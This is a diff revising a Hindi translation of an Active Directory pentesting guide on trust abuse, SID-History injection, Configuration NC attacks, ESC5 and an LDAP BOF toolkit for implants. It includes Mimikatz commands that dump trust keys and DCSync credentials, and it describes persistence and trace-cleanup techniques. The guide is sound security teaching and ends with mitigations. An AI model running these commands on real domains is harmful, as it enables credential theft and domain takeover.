-   1. इस स्थिति में kerberoast भी एक और विकल्प हो सकता है।
-3. उन **accounts को compromise** करें जो domains के बीच **pivot** कर सकते हैं।
+1. विश्वास संबंधों की **गणना करें**
+2. जाँचें कि क्या किसी **सुरक्षा प्रिंसिपल** (उपयोगकर्ता/समूह/कंप्यूटर) को **अन्य डोमेन** के संसाधनों तक **पहुँच** है—संभवतः ACE प्रविष्टियों के ज़रिए या अन्य डोमेन के समूहों का सदस्य होने के कारण। **डोमेनों के बीच संबंधों** को देखें (संभवतः इसी उद्देश्य से विश्वास संबंध बनाया गया था)।
+   1. इस मामले में kerberoast एक और विकल्प हो सकता है।
+3. **भेदें** उन **खातों** को जो डोमेनों में **पिवट** कर सकते हैं।
 
-दूसरे domain के resources तक access पाने वाले attackers के लिए तीन मुख्य तरीके हैं:
+दूसरे डोमेन के संसाधनों तक पहुँच रखने वाले हमलावर मुख्य रूप से तीन तरीकों से ऐसा कर सकते हैं:
 
-- **Local Group Membership**: Principals को machines पर local groups में जोड़ा जा सकता है, जैसे किसी server के “Administrators” group में। इससे उन्हें उस machine पर व्यापक नियंत्रण मिलता है।
-- **Foreign Domain Group Membership**: Principals, foreign domain के groups के member भी हो सकते हैं। हालांकि, इस तरीके की प्रभावशीलता trust के प्रकार और group के scope पर निर्भर करती है।
-- **Access Control Lists (ACLs)**: Principals को किसी **ACL** में, विशेष रूप से **DACL** के अंदर **ACEs** की entities के रूप में, निर्दिष्ट किया जा सकता है। इससे उन्हें विशिष्ट resources तक access मिलता है। ACLs, DACLs और ACEs के काम करने के तरीके को और गहराई से समझने के लिए, “[An ACE Up The Sleeve](https://specterops.io/assets/resources/an_ace_up_the_sleeve.pdf)” शीर्षक वाला whitepaper एक मूल्यवान resource है।<sup>[[17]](#references)</sup>
+- **स्थानीय समूह सदस्यता**: प्रिंसिपल को मशीनों के स्थानीय समूहों में जोड़ा जा सकता है, जैसे किसी सर्वर पर “Administrators” समूह में, जिससे उन्हें उस मशीन पर काफ़ी नियंत्रण मिल जाता है।
+- **विदेशी डोमेन समूह सदस्यता**: प्रिंसिपल विदेशी डोमेन के समूहों के सदस्य भी हो सकते हैं। हालाँकि, इस तरीके की प्रभावशीलता विश्वास संबंध के प्रकार और समूह के दायरे पर निर्भर करती है।
+- **एक्सेस कंट्रोल लिस्ट (ACLs)**: प्रिंसिपल को किसी **ACL** में निर्दिष्ट किया जा सकता है, विशेषकर **DACL** के भीतर **ACEs** में इकाइयों के रूप में, जिससे उन्हें विशिष्ट संसाधनों तक पहुँच मिलती है। ACLs, DACLs और ACEs की कार्यप्रणाली को गहराई से समझने के इच्छुक लोगों के लिए, “[An ACE Up The Sleeve](https://specterops.io/assets/resources/an_ace_up_the_sleeve.pdf)” शीर्षक वाला श्वेतपत्र एक अत्यंत उपयोगी संसाधन है।<sup>[[17]](#references)</sup>
 
-### Find external users/groups with permissions
+### <span class="translation-source-anchor" id="find-external-usersgroups-with-permissions"></span>अनुमतियों वाले बाहरी उपयोगकर्ता/समूह खोजें
 
-Domain में foreign security principals खोजने के लिए **`CN=<user_SID>,CN=ForeignSecurityPrincipals,DC=domain,DC=com`** जाँचें। ये **किसी external domain/forest** के user/group होंगे।
+डोमेन में विदेशी सुरक्षा प्रिंसिपल खोजने के लिए आप **`CN=<user_SID>,CN=ForeignSecurityPrincipals,DC=domain,DC=com`** देख सकते हैं। ये **किसी बाहरी डोमेन/फ़ॉरेस्ट** के उपयोगकर्ता/समूह होंगे।
 
 आप इसे **Bloodhound** में या powerview का उपयोग करके जाँच सकते हैं:
 
@@ -830,7 +830,7 @@ Get-DomainForeignUser
 Get-DomainForeignGroupMember
 ```
 
-### Child-to-Parent forest privilege escalation
+### <span class="translation-source-anchor" id="child-to-parent-forest-privilege-escalation"></span>चाइल्ड से पैरेंट फ़ॉरेस्ट में विशेषाधिकार बढ़ाना
 
 ```bash
 # From PowerView
@@ -845,7 +845,7 @@ WhenCreated     : 2/19/2021 1:28:00 PM
 WhenChanged     : 2/19/2021 1:28:00 PM
 ```
 
-डोमेन ट्रस्ट्स को enumerate करने के अन्य तरीके:
+डोमेन ट्रस्ट की गणना करने के अन्य तरीके:
 
 ```bash
 # Get DCs
@@ -860,45 +860,45 @@ nltest /server:dc.sub.domain.local /domain_trusts /all_trusts
 ```
 
 > [!WARNING]
-> **2 trusted keys** हैं, एक _Child --> Parent_ के लिए और दूसरी _Parent_ --> _Child_ के लिए।\
-> आप इससे वर्तमान domain द्वारा उपयोग की जाने वाली कुंजी ... कर सकते हैं:
+> दो **विश्वसनीय कुंजियाँ** हैं: एक _Child --> Parent_ के लिए और दूसरी _Parent_ --> _Child_ के लिए।\
+> वर्तमान डोमेन द्वारा इस्तेमाल की जाने वाली कुंजी प्राप्त करने के लिए आप यह कमांड चला सकते हैं:
 >
 > ```bash
 > Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.my.domain.local
 > Invoke-Mimikatz -Command '"lsadump::dcsync /user:dcorp\mcorp$"'
 > ```
 
-#### SID-History Injection
+#### <span class="translation-source-anchor" id="sid-history-injection"></span>SID-History इंजेक्शन
 
-SID-History injection का उपयोग करके trust का दुरुपयोग करते हुए child/parent domain में Enterprise admin के रूप में privilege escalation करें:
+SID-History इंजेक्शन के ज़रिए ट्रस्ट का दुरुपयोग करके एंटरप्राइज़ एडमिन के रूप में चाइल्ड/पैरेंट डोमेन तक विशेषाधिकार बढ़ाएँ:
 
 
 {{#ref}}
 sid-history-injection.md
 {{#endref}}
 
-#### Exploit writeable Configuration NC
+#### <span class="translation-source-anchor" id="exploit-writeable-configuration-nc"></span>लिखने योग्य Configuration NC का शोषण
 
-Active Directory (AD) environments में Configuration Naming Context (NC) का exploit कैसे किया जा सकता है, यह समझना बेहद ज़रूरी है। Configuration NC, forest में configuration data के लिए एक केंद्रीय repository है। यह data forest के हर Domain Controller (DC) पर replicate होता है, और writable DCs में Configuration NC की writable copy रहती है। इसका exploit करने के लिए, आपके पास **किसी DC पर SYSTEM privileges** होने चाहिए, बेहतर होगा कि child DC पर हों।
+यह समझना महत्वपूर्ण है कि Configuration Naming Context (NC) का शोषण कैसे किया जा सकता है। Configuration NC, Active Directory (AD) परिवेश में पूरे फ़ॉरेस्ट के कॉन्फ़िगरेशन डेटा के लिए एक केंद्रीय भंडार का काम करता है। यह डेटा फ़ॉरेस्ट के प्रत्येक डोमेन कंट्रोलर (DC) में प्रतिकृत किया जाता है, और लेखन-योग्य DC, Configuration NC की लेखन-योग्य प्रति बनाए रखते हैं। इसका फ़ायदा उठाने के लिए, आपके पास **किसी DC पर SYSTEM विशेषाधिकार** होने चाहिए, और बेहतर होगा कि वह चाइल्ड DC हो।
 
-**GPO को root DC site से link करें**
+**GPO को रूट DC साइट से लिंक करें**
 
-Configuration NC के Sites container में AD forest के सभी domain-joined computers की sites की जानकारी होती है। किसी भी DC पर SYSTEM privileges के साथ काम करके, attackers GPOs को root DC sites से link कर सकते हैं। इससे इन sites पर लागू policies में बदलाव करके root domain को compromise किया जा सकता है।
+Configuration NC के Sites कंटेनर में AD फ़ॉरेस्ट के भीतर डोमेन से जुड़े सभी कंप्यूटरों की साइटों की जानकारी होती है। किसी भी DC पर SYSTEM विशेषाधिकारों के साथ काम करके, हमलावर GPO को रूट DC साइटों से लिंक कर सकते हैं। इस कार्रवाई से इन साइटों पर लागू नीतियों में हेरफेर करके संभावित रूप से रूट डोमेन से छेड़छाड़ की जा सकती है।
 
-विस्तृत जानकारी के लिए, [Bypassing SID Filtering](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4) पर शोध देखें।<sup>[[12]](#references)</sup>
+गहन जानकारी के लिए, [SID फ़िल्टरिंग को बायपास करना](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-4) विषयक शोध देखा जा सकता है।<sup>[[12]](#references)</sup>
 
-**Forest में किसी भी gMSA को compromise करें**
+**फ़ॉरेस्ट के किसी भी gMSA से छेड़छाड़ करें**
 
-हमले का एक तरीका domain में privileged gMSAs को target करना है। gMSAs के passwords की गणना के लिए ज़रूरी KDS Root key, Configuration NC में stored होती है। किसी भी DC पर SYSTEM privileges के साथ, KDS Root key तक पहुँचना और forest में किसी भी gMSA के passwords की गणना करना संभव है।
+हमले का एक तरीका डोमेन के विशेषाधिकार-प्राप्त gMSA को निशाना बनाना है। gMSA के पासवर्ड की गणना के लिए ज़रूरी KDS Root कुंजी, Configuration NC में संग्रहीत होती है। किसी भी DC पर SYSTEM विशेषाधिकारों के साथ, KDS Root कुंजी तक पहुँचना और पूरे फ़ॉरेस्ट के किसी भी gMSA के पासवर्ड की गणना करना संभव है।
 
-विस्तृत विश्लेषण और चरण-दर-चरण मार्गदर्शन यहाँ देखें:
+विस्तृत विश्लेषण और चरण-दर-चरण मार्गदर्शन यहाँ मिल सकता है:
 
 
 {{#ref}}
 golden-dmsa-gmsa.md
 {{#endref}}
 
-पूरक delegated MSA attack (BadSuccessor – migration attributes का दुरुपयोग):
+पूरक डेलीगेटेड MSA हमला (BadSuccessor – माइग्रेशन एट्रिब्यूट का दुरुपयोग):
 
 
 {{#ref}}
@@ -907,19 +907,19 @@ badsuccessor-dmsa-migration-abuse.md
 
 अतिरिक्त बाहरी शोध: [Golden gMSA Trust Attacks](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-5)।<sup>[[13]](#references)</sup>
 
-**Schema change attack**
+**स्कीमा परिवर्तन हमला**
 
-इस तरीके के लिए धैर्य चाहिए, क्योंकि नए privileged AD objects बनने का इंतज़ार करना पड़ता है। SYSTEM privileges के साथ, attacker किसी भी user को सभी classes पर पूरा control देने के लिए AD Schema में बदलाव कर सकता है। इससे नए बनाए गए AD objects तक अनधिकृत पहुँच और उन पर नियंत्रण मिल सकता है।
+इस तरीके में धैर्य की आवश्यकता होती है—नए विशेषाधिकार-प्राप्त AD ऑब्जेक्ट बनने की प्रतीक्षा करनी पड़ती है। SYSTEM विशेषाधिकारों के साथ, हमलावर किसी भी उपयोगकर्ता को सभी क्लास पर पूर्ण नियंत्रण देने के लिए AD Schema में बदलाव कर सकता है। इससे नए बनाए गए AD ऑब्जेक्ट तक अनधिकृत पहुँच और उन पर नियंत्रण मिल सकता है।
 
 आगे पढ़ें: [Schema Change Trust Attacks](https://itm8.com/articles/sid-filter-as-security-boundary-between-domains-part-6)।<sup>[[14]](#references)</sup>
 
-**From DA to EA with ADCS ESC5**
+**ADCS ESC5 के ज़रिए DA से EA तक**
 
-ADCS ESC5 vulnerability में Public Key Infrastructure (PKI) objects पर control हासिल करके ऐसा certificate template बनाया जाता है, जो forest में किसी भी user के रूप में authentication की सुविधा देता है। चूँकि PKI objects Configuration NC में रहते हैं, इसलिए writable child DC को compromise करने पर ESC5 attacks किए जा सकते हैं।
+ADCS ESC5 भेद्यता, Public Key Infrastructure (PKI) ऑब्जेक्ट पर नियंत्रण को निशाना बनाती है, ताकि ऐसा सर्टिफ़िकेट टेम्पलेट बनाया जा सके जो फ़ॉरेस्ट के किसी भी उपयोगकर्ता के रूप में प्रमाणीकरण की अनुमति देता है। चूँकि PKI ऑब्जेक्ट Configuration NC में रहते हैं, इसलिए लेखन-योग्य चाइल्ड DC से छेड़छाड़ करने पर ESC5 हमले किए जा सकते हैं।
 
-इसके बारे में अधिक जानकारी [From DA to EA with ESC5](https://specterops.io/blog/2023/05/16/from-da-to-ea-with-esc5/) में पढ़ें।<sup>[[15]](#references)</sup> जिन परिस्थितियों में ADCS मौजूद नहीं है, वहाँ attacker ज़रूरी components सेट up कर सकता है, जैसा कि [Escalating from Child Domain Admins to Enterprise Admins](https://www.pkisolutions.com/escalating-from-child-domains-admins-to-enterprise-admins-in-5-minutes-by-abusing-ad-cs-a-follow-up/) में बताया गया है।<sup>[[16]](#references)</sup>
+इस बारे में अधिक जानकारी [ESC5 के ज़रिए DA से EA तक](https://specterops.io/blog/2023/05/16/from-da-to-ea-with-esc5/) में पढ़ी जा सकती है।<sup>[[15]](#references)</sup> जिन परिस्थितियों में ADCS मौजूद नहीं है, वहाँ हमलावर आवश्यक घटक स्थापित कर सकता है, जैसा कि [चाइल्ड डोमेन एडमिन से एंटरप्राइज़ एडमिन तक विशेषाधिकार बढ़ाना](https://www.pkisolutions.com/escalating-from-child-domains-admins-to-enterprise-admins-in-5-minutes-by-abusing-ad-cs-a-follow-up/) में बताया गया है।<sup>[[16]](#references)</sup>
 
-### External Forest Domain - One-Way (Inbound) or bidirectional
+### <span class="translation-source-anchor" id="external-forest-domain---one-way-inbound-or-bidirectional"></span>बाहरी फ़ॉरेस्ट डोमेन - एकतरफ़ा (इनबाउंड) या द्विदिश
 
 ```bash
 Get-DomainTrust
@@ -932,14 +932,14 @@ WhenCreated     : 2/19/2021 10:50:56 PM
 WhenChanged     : 2/19/2021 10:50:56 PM
 ```
 
-इस परिदृश्य में एक बाहरी domain आपके domain पर **trust करता है**, जिससे आपको उस पर **अनिर्धारित permissions** मिलती हैं। आपको यह पता लगाना होगा कि आपके domain के **कौन-से principals** को बाहरी domain पर **किस तरह की access** है, और फिर उसका exploit करने की कोशिश करनी होगी:
+इस परिदृश्य में, किसी बाहरी डोमेन द्वारा **आपके डोमेन पर भरोसा किया जाता है** , जिससे आपको उस पर **अनिर्धारित अनुमतियाँ** मिलती हैं। आपको यह पता लगाना होगा कि **आपके डोमेन के किन प्रिंसिपल्स को बाहरी डोमेन पर किस तरह की पहुँच** प्राप्त है, और फिर उसका फ़ायदा उठाने की कोशिश करनी होगी:
 
 
 {{#ref}}
 external-forest-domain-oneway-inbound.md
 {{#endref}}
 
-### External Forest Domain - One-Way (Outbound)
+### <span class="translation-source-anchor" id="external-forest-domain---one-way-outbound"></span>बाहरी फ़ॉरेस्ट डोमेन - एकतरफ़ा (आउटबाउंड)
 
 ```bash
 Get-DomainTrust -Domain current.local
@@ -953,49 +953,49 @@ WhenCreated     : 2/19/2021 10:15:24 PM
 WhenChanged     : 2/19/2021 10:15:24 PM
 ```
 
-इस scenario में **आपका domain**, किसी **दूसरे domain** के principal को कुछ **privileges** दे रहा है।
+इस परिदृश्य में **आपका डोमेन** किसी **अलग डोमेन** के प्रिंसिपल को कुछ **विशेषाधिकार** देने के लिए **भरोसा कर रहा है**।
 
-हालाँकि, जब trusting domain द्वारा किसी domain पर **trust** किया जाता है, तो trusted domain एक **user बनाता है**, जिसका **नाम अनुमानित किया जा सकता है** और जिसका **password, trusted password** होता है। इसका मतलब है कि **trusting domain के किसी user तक पहुँचकर trusted domain में प्रवेश करना** संभव है, ताकि उसकी enumeration की जा सके और अधिक privileges तक पहुँचने की कोशिश की जा सके:
+हालाँकि, जब भरोसा करने वाला डोमेन किसी **डोमेन पर भरोसा करता है** , तो विश्वसनीय डोमेन एक **उपयोगकर्ता बनाता है** जिसका **नाम पहले से अनुमानित किया जा सकता है** और जिसका **पासवर्ड, विश्वसनीय डोमेन का पासवर्ड होता है**। इसका मतलब है कि **विश्वास करने वाले डोमेन के किसी उपयोगकर्ता तक पहुँचकर विश्वसनीय डोमेन में प्रवेश करना** , उसकी गणना करना और फिर अधिक विशेषाधिकार प्राप्त करने की कोशिश करना संभव है:
 
 
 {{#ref}}
 external-forest-domain-one-way-outbound.md
 {{#endref}}
 
-trusted domain को compromise करने का एक और तरीका है, domain trust की **विपरीत दिशा** में बनाया गया [**SQL trusted link**](abusing-ad-mssql.md#mssql-trusted-links) ढूँढ़ना (यह बहुत आम नहीं है)।
+विश्वसनीय डोमेन से छेड़छाड़ करने का एक अन्य तरीका, डोमेन ट्रस्ट की **विपरीत दिशा** में बनाया गया [**SQL विश्वसनीय लिंक**](abusing-ad-mssql.md#mssql-trusted-links) ढूँढ़ना है (जो बहुत आम नहीं है)।
 
-trusted domain को compromise करने का एक और तरीका है, ऐसी machine पर इंतज़ार करना जहाँ **trusted domain का कोई user** **RDP** के ज़रिए login कर सके। फिर attacker, RDP session process में code inject करके वहाँ से **victim के origin domain तक पहुँच** सकता है।\
-इसके अलावा, अगर **victim ने अपनी hard drive mount की हुई थी**, तो attacker **RDP session** process से **hard drive के startup folder** में **backdoors** रख सकता है। इस technique को **RDPInception** कहते हैं।
+विश्वसनीय डोमेन से छेड़छाड़ करने का एक और तरीका यह है कि ऐसी मशीन पर प्रतीक्षा करें जहाँ **विश्वसनीय डोमेन का कोई उपयोगकर्ता लॉग इन करने के लिए पहुँच सकता हो**—**RDP** के ज़रिए। इसके बाद, हमलावर RDP सत्र प्रक्रिया में कोड इंजेक्ट कर सकता है और वहाँ से **पीड़ित के मूल डोमेन तक पहुँच सकता है**।\
+इसके अलावा, यदि **पीड़ित ने अपनी हार्ड ड्राइव माउंट की हुई हो**, तो हमलावर **RDP सत्र** प्रक्रिया से हार्ड ड्राइव के **स्टार्टअप फ़ोल्डर** में **बैकडोर** रख सकता है। इस तकनीक को **RDPInception** कहते हैं।
 
 
 {{#ref}}
 rdp-sessions-abuse.md
 {{#endref}}
 
-### Domain trust के दुरुपयोग को कम करना
+### <span class="translation-source-anchor" id="domain-trust-abuse-mitigation"></span>डोमेन ट्रस्ट के दुरुपयोग को कम करना
 
-### **SID Filtering:**
+### <span class="translation-source-anchor" id="sid-filtering"></span>**SID फ़िल्टरिंग:**
 
-- Forest trusts के पार SID history attribute का फ़ायदा उठाने वाले attacks का जोखिम, SID Filtering से कम होता है। यह सभी inter-forest trusts पर default रूप से सक्रिय होता है। यह इस मान्यता पर आधारित है कि intra-forest trusts सुरक्षित हैं; Microsoft के अनुसार security boundary domain के बजाय forest है।
-- हालाँकि, एक समस्या है: SID filtering applications और user access में बाधा डाल सकता है, इसलिए कभी-कभी इसे निष्क्रिय कर दिया जाता है।
+- फ़ॉरेस्ट ट्रस्ट के पार SID इतिहास विशेषता का फ़ायदा उठाने वाले हमलों का जोखिम SID फ़िल्टरिंग से कम होता है, जो डिफ़ॉल्ट रूप से सभी इंटर-फ़ॉरेस्ट ट्रस्ट पर सक्रिय रहती है। यह इस धारणा पर आधारित है कि इंट्रा-फ़ॉरेस्ट ट्रस्ट सुरक्षित हैं; Microsoft के रुख के अनुसार, सुरक्षा सीमा डोमेन के बजाय फ़ॉरेस्ट है।
+- हालाँकि, इसमें एक पेच है: SID फ़िल्टरिंग अनुप्रयोगों और उपयोगकर्ता की पहुँच में बाधा डाल सकती है, इसलिए इसे कभी-कभी निष्क्रिय कर दिया जाता है।
 
-### **Selective Authentication:**
+### <span class="translation-source-anchor" id="selective-authentication"></span>**चयनात्मक प्रमाणीकरण:**
 
-- Inter-forest trusts के लिए, Selective Authentication का उपयोग यह सुनिश्चित करता है कि दोनों forests के users स्वतः authenticate न हों। इसके बजाय, trusting domain या forest के domains और servers तक पहुँचने के लिए users को स्पष्ट permissions की आवश्यकता होती है।
-- ध्यान दें कि ये उपाय writable Configuration Naming Context (NC) के exploitation या trust account पर होने वाले attacks से सुरक्षा नहीं देते।
+- इंटर-फ़ॉरेस्ट ट्रस्ट के लिए चयनात्मक प्रमाणीकरण का उपयोग यह सुनिश्चित करता है कि दोनों फ़ॉरेस्ट के उपयोगकर्ता अपने-आप प्रमाणित न हों। इसके बजाय, उपयोगकर्ताओं को ट्रस्ट देने वाले डोमेन या फ़ॉरेस्ट के डोमेन और सर्वर तक पहुँचने के लिए स्पष्ट अनुमतियाँ आवश्यक होती हैं।
+- ध्यान दें कि ये उपाय लिखने योग्य Configuration Naming Context (NC) के शोषण या ट्रस्ट खाते पर होने वाले हमलों से सुरक्षा नहीं देते।
 
-[**ired.team पर domain trusts के बारे में अधिक जानकारी।**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/child-domain-da-to-ea-in-parent-domain)<sup>[[3]](#references)</sup>
+[**ired.team पर डोमेन ट्रस्ट के बारे में अधिक जानकारी।**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/child-domain-da-to-ea-in-parent-domain)<sup>[[3]](#references)</sup>
 
-## On-Host Implants से LDAP-आधारित AD का दुरुपयोग
+## <span class="translation-source-anchor" id="ldap-based-ad-abuse-from-on-host-implants"></span>होस्ट पर मौजूद इम्प्लांट से LDAP-आधारित AD का दुरुपयोग
 
-[LDAP BOF Collection](https://github.com/P0142/LDAP-Bof-Collection), bloodyAD-शैली के LDAP primitives को x64 Beacon Object Files के रूप में फिर से implement करता है, जो पूरी तरह on-host implant (जैसे Adaptix C2) के अंदर चलते हैं। Operators `git clone https://github.com/P0142/ldap-bof-collection.git && cd ldap-bof-collection && make` चलाकर pack compile करते हैं, `ldap.axs` load करते हैं और फिर beacon से `ldap <subcommand>` call करते हैं। सारा traffic LDAP (389) पर मौजूदा logon security context का उपयोग करके signing/sealing के साथ, या LDAPS (636) पर auto certificate trust के साथ चलता है; इसलिए socks proxies या disk artifacts की आवश्यकता नहीं होती।<sup>[[4]](#references)</sup>
+[LDAP BOF Collection](https://github.com/P0142/LDAP-Bof-Collection), bloodyAD-शैली के LDAP प्रिमिटिव को x64 Beacon Object Files के रूप में फिर से लागू करता है, जो पूरी तरह होस्ट पर मौजूद इम्प्लांट (जैसे, Adaptix C2) के भीतर चलते हैं। ऑपरेटर `git clone https://github.com/P0142/ldap-bof-collection.git && cd ldap-bof-collection && make` के साथ पैक को कंपाइल करते हैं, `ldap.axs` लोड करते हैं, और फिर बीकन से `ldap <subcommand>` कॉल करते हैं। सारा ट्रैफ़िक LDAP (389) पर मौजूदा लॉगऑन सुरक्षा संदर्भ के तहत साइनिंग/सीलिंग के साथ, या ऑटो-सर्टिफ़िकेट ट्रस्ट वाले LDAPS (636) पर चलता है; इसलिए सॉक्स प्रॉक्सी या डिस्क आर्टिफ़ैक्ट की ज़रूरत नहीं होती।<sup>[[4]](#references)</sup>
 
-### Implant-side LDAP enumeration
+### <span class="translation-source-anchor" id="implant-side-ldap-enumeration"></span>इम्प्लांट की ओर से LDAP गणना
 
-- `get-users`, `get-computers`, `get-groups`, `get-usergroups`, और `get-groupmembers` short names/OU paths को full DNs में resolve करते हैं और संबंधित objects dump करते हैं।
-- `get-object`, `get-attribute`, और `get-domaininfo`, arbitrary attributes (security descriptors सहित) और `rootDSE` से forest/domain metadata प्राप्त करते हैं।
-- `get-uac`, `get-spn`, `get-delegation`, और `get-rbcd`, roasting candidates, delegation settings, और LDAP से सीधे मौजूदा [Resource-based Constrained Delegation](resource-based-constrained-delegation.md) descriptors दिखाते हैं।
-- `get-acl` और `get-writable --detailed`, trustees, rights (GenericAll/WriteDACL/WriteOwner/attribute writes), और inheritance की सूची बनाने के लिए DACL parse करते हैं, जिससे ACL privilege escalation के संभावित targets तुरंत मिल जाते हैं।
+- `get-users`, `get-computers`, `get-groups`, `get-usergroups`, और `get-groupmembers` छोटे नामों/OU पथों को पूर्ण DN में बदलते हैं और उनसे संबंधित ऑब्जेक्ट डंप करते हैं।
+- `get-object`, `get-attribute`, और `get-domaininfo` मनमानी विशेषताएँ (सुरक्षा डिस्क्रिप्टर सहित) तथा `rootDSE` से फ़ॉरेस्ट/डोमेन का मेटाडेटा प्राप्त करते हैं।
+- `get-uac`, `get-spn`, `get-delegation`, और `get-rbcd` LDAP से ही पासवर्ड-क्रैकिंग के संभावित लक्ष्य, डेलिगेशन सेटिंग और मौजूदा [संसाधन-आधारित सीमित डेलिगेशन](resource-based-constrained-delegation.md) डिस्क्रिप्टर दिखाते हैं।
+- `get-acl` और `get-writable --detailed` DACL को पार्स करके ट्रस्टी, अधिकार (GenericAll/WriteDACL/WriteOwner/विशेषता लिखने के अधिकार) और इनहेरिटेंस की सूची देते हैं, जिससे ACL विशेषाधिकार-वृद्धि के लिए तुरंत लक्ष्य मिल जाते हैं।
 
 ```powershell
 ldap get-users --ldaps
@@ -1004,105 +1004,105 @@ ldap get-writable --detailed
 ldap get-acl "CN=Tier0,OU=Admins,DC=corp,DC=local"
 ```
 
-### escalation और persistence के लिए LDAP write primitives
+### <span class="translation-source-anchor" id="ldap-write-primitives-for-escalation--persistence"></span>विशेषाधिकार-वृद्धि और स्थायित्व के लिए LDAP लेखन प्रिमिटिव
 
-- Object creation BOFs (`add-user`, `add-computer`, `add-group`, `add-ou`) ऑपरेटर को उन सभी जगहों पर नए principals या machine accounts तैयार करने देते हैं जहाँ OU rights मौजूद हों। Write-property rights मिलने पर `add-groupmember`, `set-password`, `add-attribute`, और `set-attribute` सीधे targets को hijack करते हैं।
-- `add-ace`, `set-owner`, `add-genericall`, `add-genericwrite`, और `add-dcsync जैसे ACL-केंद्रित commands किसी भी AD object पर WriteDACL/WriteOwner को password resets, group membership control, या DCSync replication privileges में बदल देते हैं—और PowerShell/ADSI artifacts छोड़े बिना। `remove-*` वाले counterparts जोड़े गए ACEs को साफ़ करते हैं।
+- ऑब्जेक्ट बनाने वाले BOF (`add-user`, `add-computer`, `add-group`, `add-ou`) ऑपरेटर को उन जगहों पर नए प्रिंसिपल या मशीन खाते तैयार करने देते हैं जहाँ OU के अधिकार उपलब्ध हों। लेखन-गुणधर्म के अधिकार मिल जाने पर `add-groupmember`, `set-password`, `add-attribute`, और `set-attribute` सीधे लक्ष्यों पर नियंत्रण कर लेते हैं।
+- ACL-केंद्रित कमांड, जैसे `add-ace`, `set-owner`, `add-genericall`, `add-genericwrite`, और `add-dcsync`, किसी भी AD ऑब्जेक्ट पर WriteDACL/WriteOwner को पासवर्ड रीसेट, समूह सदस्यता पर नियंत्रण, या PowerShell/ADSI आर्टिफ़ैक्ट छोड़े बिना DCSync प्रतिकृति विशेषाधिकारों में बदल देते हैं। `remove-*` समकक्ष कमांड इंजेक्ट किए गए ACE को साफ़ करते हैं।
 
-### Delegation, roasting, और Kerberos का दुरुपयोग
+### <span class="translation-source-anchor" id="delegation-roasting-and-kerberos-abuse"></span>प्रतिनिधिमंडल, रोस्टिंग और Kerberos का दुरुपयोग
 
-- `add-spn`/`set-spn` तुरंत किसी compromised user को Kerberoastable बनाते हैं; `add-asreproastable` (UAC toggle) password को छुए बिना उसे AS-REP roasting के लिए चिह्नित करता है।
-- Delegation macros (`add-delegation`, `set-delegation`, `add-constrained`, `add-unconstrained`, `add-rbcd`) beacon से `msDS-AllowedToDelegateTo`, UAC flags, या `msDS-AllowedToActOnBehalfOfOtherIdentity` को फिर से लिखते हैं। इससे constrained/unconstrained/RBCD attack paths सक्षम होते हैं और remote PowerShell या RSAT की ज़रूरत नहीं रहती।
+- `add-spn`/`set-spn` तुरंत एक समझौता किए गए उपयोगकर्ता को Kerberoastable बना देते हैं; `add-asreproastable` (UAC टॉगल) पासवर्ड को छुए बिना उसे AS-REP रोस्टिंग के लिए चिह्नित करता है।
+- प्रतिनिधिमंडल मैक्रो (`add-delegation`, `set-delegation`, `add-constrained`, `add-unconstrained`, `add-rbcd`) बीकन से `msDS-AllowedToDelegateTo`, UAC फ़्लैग या `msDS-AllowedToActOnBehalfOfOtherIdentity` को फिर से लिखते हैं, जिससे constrained/unconstrained/RBCD हमले के रास्ते सक्षम होते हैं और रिमोट PowerShell या RSAT की ज़रूरत समाप्त हो जाती है।
 
-### sidHistory injection, OU relocation, और attack surface को आकार देना
+### <span class="translation-source-anchor" id="sidhistory-injection-ou-relocation-and-attack-surface-shaping"></span>sidHistory इंजेक्शन, OU स्थानांतरण और हमले की सतह को आकार देना
 
-- `add-sidhistory` किसी नियंत्रित principal के SID history में privileged SIDs inject करता है (देखें [SID-History Injection](sid-history-injection.md)), जिससे पूरी तरह LDAP/LDAPS के ज़रिए stealthy access inheritance मिलता है।
-- `move-object` computers या users का DN/OU बदलता है, जिससे attacker assets को delegated rights के दायरे में ला सकता है और फिर `set-password`, `add-groupmember`, या `add-spn` का इस्तेमाल कर सकता है। move permissions और inheritance checks के लिए [OU relocation and inherited rights](acl-persistence-abuse/#moving-an-object-into-inherited-ou-permissions) देखें।
-- सीमित दायरे वाले removal commands (`remove-attribute`, `remove-delegation`, `remove-rbcd`, `remove-uac`, `remove-groupmember`, आदि) operator को credentials या persistence हासिल करने के बाद तेज़ी से rollback करने देते हैं, जिससे telemetry कम से कम रहती है।
+- `add-sidhistory` नियंत्रित प्रिंसिपल के SID इतिहास में विशेषाधिकार प्राप्त SID इंजेक्ट करता है ([SID-History Injection](sid-history-injection.md) देखें), जिससे LDAP/LDAPS के ज़रिए पूरी तरह से चुपचाप पहुँच विरासत में मिलती है।
+- `move-object` कंप्यूटरों या उपयोगकर्ताओं का DN/OU बदलता है, जिससे हमलावर `set-password`, `add-groupmember` या `add-spn` का उपयोग करने से पहले संपत्तियों को सौंपे गए अधिकारों के दायरे में ला सकता है। स्थानांतरण की अनुमतियों और विरासत जाँचों के लिए [OU स्थानांतरण और विरासत में मिले अधिकार](acl-persistence-abuse/#moving-an-object-into-inherited-ou-permissions) देखें।
+- सीमित दायरे वाले हटाने के कमांड (`remove-attribute`, `remove-delegation`, `remove-rbcd`, `remove-uac`, `remove-groupmember` आदि) ऑपरेटर द्वारा क्रेडेंशियल या पर्सिस्टेंस हासिल कर लेने के बाद तुरंत बदलाव वापस लेने देते हैं, जिससे टेलीमेट्री न्यूनतम रहती है।
 
-## AD -> Azure और Azure -> AD
+## <span class="translation-source-anchor" id="ad---azure--azure---ad"></span>AD -> Azure और Azure -> AD
 
 
 {{#ref}}
 https://cloud.hacktricks.wiki/en/pentesting-cloud/azure-security/az-lateral-movement-cloud-on-prem/azure-ad-connect-hybrid-identity/index.html
 {{#endref}}
 
-## कुछ सामान्य बचाव
+## <span class="translation-source-anchor" id="some-general-defenses"></span>कुछ सामान्य बचाव उपाय
 
-[**यहाँ credentials को सुरक्षित रखने के तरीके के बारे में और जानें।**](../stealing-credentials/credentials-protections.md)
+[**क्रेडेंशियल की सुरक्षा के बारे में यहाँ और जानें।**](../stealing-credentials/credentials-protections.md)
 
-### **Credential सुरक्षा के लिए रक्षात्मक उपाय**
